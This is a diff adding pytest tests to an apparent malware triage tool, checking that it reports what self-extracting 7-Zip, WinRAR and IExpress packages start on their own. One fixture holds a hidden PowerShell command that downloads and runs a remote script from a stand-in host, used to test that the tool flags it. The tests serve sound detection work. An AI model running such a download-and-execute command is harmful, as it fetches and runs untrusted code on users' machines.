@@ -56,6 +56,7 @@ from maltriage import extractors as extractors_module
 from maltriage import archives as archives_module
 from maltriage import ppmd, rar, rarlz
 from maltriage import sevenzip as sevenzip_module
+from maltriage import sfx as sfx_module
 from maltriage import ole as ole_module
 from maltriage import vba as vba_module
 from maltriage import msdoc as msdoc_module
@@ -19408,3 +19409,165 @@ def test_a_damaged_rar_costs_nothing_but_itself(seed):
                 with contextlib.suppress(ValueError, EOFError):
                     while out < 1 << 20 and (piece := content.read(65536)):
                         out += len(piece)
+
+
+# --------------------------------------------- what a self-extracting archive starts (v0.7.47)
+
+
+def _settings_7z(*lines, language=""):
+    return (f";!@Install@!UTF-8{language}!\r\n" + "\r\n".join(lines) + "\r\n;!@InstallEnd@!\r\n").encode()
+
+
+#: How 7-Zip's modules have the mark they look for, so as not to find themselves.
+_MODULE_7Z = build_pe(imports=DEMO_IMPORTS, sections=[(".text", SECTION_CODE, _quiet(0x400)),
+                                                      (".data", SECTION_DATA, b",!@Install@!UTF-8!\0,!@InstallEnd@!\0" + bytes(200))])
+
+
+def _starts(report):
+    found = [f for f in report.findings if f["key"] == "sfx_starts_by_itself"]
+    return {e["name"]: e["value"] for e in found[0]["evidence"]} if found else None
+
+
+@pytest.mark.parametrize("lines, starts", [
+    (['Title="A, \\"quoted\\""', 'BeginPrompt="Sure?"', 'RunProgram="up.exe /S"'], {"starts": 1, "silent": 0}),
+    (['ExecuteFile="up.exe"', 'ExecuteParameters="/q"', 'Progress="no"'], {"starts": 1, "silent": 1}),
+    (['Progress="no"', 'BeginPrompt="Sure?"', 'RunProgram="up.exe"'], {"starts": 1, "silent": 0}),
+    (['GUIMode="2"', 'RunProgram="nowait:HidCon:cmd /c a.cmd"', 'RunProgram="up.exe"', 'RunProgram=""'],
+     {"starts": 2, "silent": 1, "hidden": 1}),
+    (['RunProgram="fm20:hidcon:\\"%%T\\\\a b.cmd\\""'], {"starts": 1, "silent": 0, "hidden": 1}),
+    (['RunProgram="C:\\\\hidcon:x.exe"'], {"starts": 1, "silent": 0}),
+    (['; RunProgram="up.exe"', 'AutoInstall="up.exe"', 'Title="RunProgram=up.exe"'], None)])
+def test_what_a_7z_behind_a_program_starts_is_said(write, lines, starts):
+    report = analyse(write("a.exe", _STUB + _settings_7z(*lines) + _build_7z([("up.exe", _HELD)])))
+    assert _starts(report) == starts
+    settings = next(c for c in report.children if c.filename == "archive settings.txt")
+    assert settings.data["hashes"]["sha256"] == _sha256_of("\r\n".join(lines).encode())
+    if starts:
+        found = _finding_of(report, "sfx_starts_by_itself")
+        assert found["severity"] == "low" and "up.exe" not in found["detail"]
+        assert ("shows nothing" in found["detail"]) == bool(starts["silent"])
+        assert ("window hidden" in found["detail"]) == bool(starts.get("hidden") and not starts["silent"])
+    # Its files are counted without it.
+    assert "holding 1 file(s)" in _finding_of(report, "self_extracting")["detail"]
+
+
+def test_a_7z_module_that_is_told_nothing_starts_setup_exe(write):
+    """What 7-Zip's own module does, with no settings or none that say what."""
+    for settings in (b"", _settings_7z('Title="only"')):
+        for name, starts in (("Setup.exe", 1), ("sub/setup.exe", None), ("up.exe", None)):
+            data = settings + _build_7z([(name, _HELD)])
+            expected = {"starts": 1, "silent": 0} if starts else None
+            assert _starts(analyse(write("a.exe", _MODULE_7Z + data))) == expected, (settings, name)
+            # Another program does nothing of the kind.
+            assert _starts(analyse(write("b.exe", _STUB + data))) is None
+    said = _MODULE_7Z + _settings_7z('RunProgram="a.exe"', 'RunProgram="b.exe"') + _build_7z([("setup.exe", _HELD)])
+    assert _starts(analyse(write("c.exe", said)))["starts"] == 2
+
+
+def test_the_settings_of_a_7z_are_looked_for_where_its_module_does(write):
+    settings, packed = _settings_7z('RunProgram="up.exe"'), _build_7z([("up.exe", _HELD)])
+    inside = build_pe(imports=DEMO_IMPORTS, sections=[(".text", SECTION_CODE, _quiet(0x400)), (".data", SECTION_DATA, bytes(64) + settings + bytes(64))])
+    behind = _settings_7z('RunProgram="up.exe"', language=":Language:1033") + b"\r\n" + \
+        _settings_7z('RunProgram="up.exe"', 'RunProgram="b.exe"', language=":Language:1049")
+    for data, starts in ((inside + packed, 1), (_STUB + packed + bytes(100) + settings, 1), (_STUB + behind + packed, 2),
+                         (_STUB + settings + bytes(500) + _settings_7z('RunProgram="a"', 'RunProgram="b"') + packed, 1)):
+        assert _starts(analyse(write("a.exe", data)))["starts"] == starts
+    # What has no end, or a zero in it, the module does not take.
+    for bad in (settings[:-20], settings.replace(b"up.", b"u\0.")):
+        assert _starts(analyse(write("b.exe", _STUB + bad + packed))) is None
+    section = build_pe(imports=DEMO_IMPORTS, sections=[(".text", SECTION_CODE, _quiet(0x400)), (".data", SECTION_DATA, bytes(64) + settings + packed + bytes(64))])
+    assert _starts(analyse(write("c.exe", section)))["starts"] == 1
+    twice = analyse(write("d.exe", _STUB + settings + packed + _build_7z([("b.txt", _TEXT)])))
+    assert [c.filename for c in twice.children].count("archive settings.txt") == 1
+    endless = settings[:settings.index(b";!@InstallEnd")]
+    assert sfx_module.seven_zip(lambda at, size: endless[at:at + size], 100)[:2] == (
+        {"starts": 0, "hidden": False, "silent": False, "deletes": 0}, b"")
+    gone = _settings_7z('SelfDelete="1"', 'Delete="a.txt"', 'Delete=""', 'RunProgram="a"')
+    assert sfx_module.seven_zip(lambda at, size: gone[at:at + size], 100)[0]["deletes"] == 2
+    far = bytes(3 << 20) + settings + bytes(3 << 20)
+    read = lambda at, size: far[at:at + size]
+    assert sfx_module.seven_zip(read, (3 << 20) + len(settings))[0]["starts"] == 1
+    assert sfx_module.seven_zip(read, 1 << 20)[0]["starts"] == 0
+
+
+def test_a_command_in_the_settings_is_read_like_any_script(write):
+    """Though the archive is encrypted, what it starts is not."""
+    line = 'RunProgram="powershell -w hidden -nop -c \\"IEX (New-Object Net.WebClient).DownloadString(\'http://a.test/a.ps1\')\\""'
+    report = analyse(write("a.exe", _STUB + _settings_7z(line) + _build_7z([("a.bin", _HELD)], encrypted=True)))
+    settings, = report.children
+    assert _finding_of(settings, "script_dropper")["severity"] == "medium"
+    assert _finding_of(report, "archive_encrypted") and _starts(report) == {"starts": 1, "silent": 0}
+
+
+def test_what_a_zip_made_by_winrar_starts_is_said(write):
+    def packed(comment):
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as z:
+            z.writestr("up.exe", _HELD)
+            z.comment = comment
+        return out.getvalue()
+    script = b";The comment below contains SFX script commands\r\n\r\nSetup=up.exe\r\nTempMode\r\nSilent=1\r\n"
+    report = analyse(write("a.exe", _STUB + packed(script)))
+    assert _starts(report) == {"starts": 1, "silent": 1}
+    assert "archive script.txt" in [c.filename for c in report.children]
+    for name, data in (("a.zip", packed(script)), ("b.exe", _STUB + packed(b"made on a Tuesday"))):
+        report = analyse(write(name, data))
+        assert _starts(report) is None and [c.filename for c in report.children] == ["up.exe"]
+
+
+def _iexpress(run, after=b"<None>\0", show=0, cabinet=True, **more):
+    named = {"RUNPROGRAM": run, "POSTRUNPROGRAM": after, "SHOWWINDOW": struct.pack("<I", show), "TITLE": b"Up\0", **more}
+    if cabinet:
+        named["CABINET"] = build_cab([("up.exe", _HELD)])
+    return build_pe(imports=DEMO_IMPORTS, sections=[(".text", SECTION_CODE, _quiet(0x400))],
+                    resources=[(3, _picture(63)), *((10, data, name) for name, data in named.items()), (10, b"other", 7)])
+
+
+def test_what_an_iexpress_package_starts_is_said(write):
+    report = analyse(write("a.exe", _iexpress(b"up.exe\0", b"cmd /c b.cmd\0", show=1, ADMQCMD=b"up.exe /q\0")))
+    assert _starts(report) == {"starts": 2, "silent": 0, "hidden": 1}
+    settings = next(c for c in report.children if c.filename == "package settings.txt")
+    assert settings.data["hashes"]["sha256"] == _sha256_of(b"RUNPROGRAM=up.exe\r\nPOSTRUNPROGRAM=cmd /c b.cmd\r\nADMQCMD=up.exe /q\r\n")
+    assert _sha256_of(_HELD) in {c.data["hashes"]["sha256"] for c in report.children}
+    assert _starts(analyse(write("b.exe", _iexpress(b"up.exe\0")))) == {"starts": 1, "silent": 0}
+    for none in (_iexpress(b"<None>\0"), _iexpress(b""), _iexpress(b"<NONE>\0", show=1)):
+        report = analyse(write("c.exe", none))
+        assert _starts(report) is None and [c.filename for c in report.children] == ["up.exe"]
+    assert _starts(analyse(write("d.exe", _iexpress(b"up.exe\0", cabinet=False)))) is None
+    assert sfx_module.iexpress({"RUNPROGRAM": b"up.exe"}) == ({}, b"")
+    # A 7z with settings that say less, behind one, does not hide what it starts.
+    both = _iexpress(b"up.exe\0", b"b.exe\0") + _settings_7z('Title="x"') + _build_7z([("a.txt", _TEXT)])
+    assert _starts(analyse(write("e.exe", both)))["starts"] == 2
+
+
+def test_named_resources_are_read_and_a_directory_that_lies_is_survived():
+    program = _iexpress(b"up.exe\0")
+    read = lambda at, size: program[at:at + size]
+    found = resources_module.named(read, len(program), sfx_module.IEXPRESS)
+    assert found["RUNPROGRAM"] == b"up.exe\0" and set(found) == {"RUNPROGRAM", "POSTRUNPROGRAM", "SHOWWINDOW", "CABINET"}
+    assert resources_module.named(read, len(program), ("CABINET",), most=10) == {"CABINET": found["CABINET"][:10]}
+    small = build_pe(resources=[(10, b"up.exe", "RunProgram"), (10, b"x", 7), (3, b"y", "CABINET")])
+    assert resources_module.named(lambda at, size: small[at:at + size], len(small), sfx_module.IEXPRESS) == {"RUNPROGRAM": b"up.exe"}
+    root, end = resources_module._directory(read, len(program))
+    chance = random.Random(47)
+    for _ in range(400):
+        broken = bytearray(program)
+        for _ in range(3):
+            broken[chance.randrange(root, min(end, root + 600))] = chance.randrange(256)
+        resources_module.named(lambda at, size: bytes(broken[at:at + size]), len(broken), sfx_module.IEXPRESS)
+        resources_module.declared(lambda at, size: bytes(broken[at:at + size]), len(broken))
+    assert resources_module.named(lambda at, size: b"", 0, ("A",)) == {}
+
+
+def test_a_file_of_a_few_words_is_not_called_random(write):
+    line = "The quick brown fox jumps over 12 lazy dogs, twice; then more."
+    for size in (20, 60):
+        report = analyse(write("a.txt", line[:size].encode()))
+        assert "high_file_entropy" not in {f["key"] for f in report.findings}
+        assert report.data["entropy"]["whole_file_finding_withheld"] == "too small to tell"
+        assert "measuring the compression" not in cli.render_human(report)
+    noise = random.Random(4).randbytes(256)
+    assert "high_file_entropy" in {f["key"] for f in analyse(write("b.bin", noise)).findings}
+    assert "high_file_entropy" not in {f["key"] for f in analyse(write("c.bin", noise[:255])).findings}
+    packed = gzip.compress(random.Random(5).randbytes(20_000))
+    assert "measuring the compression" in cli.render_human(analyse(write("a.gz", packed)))
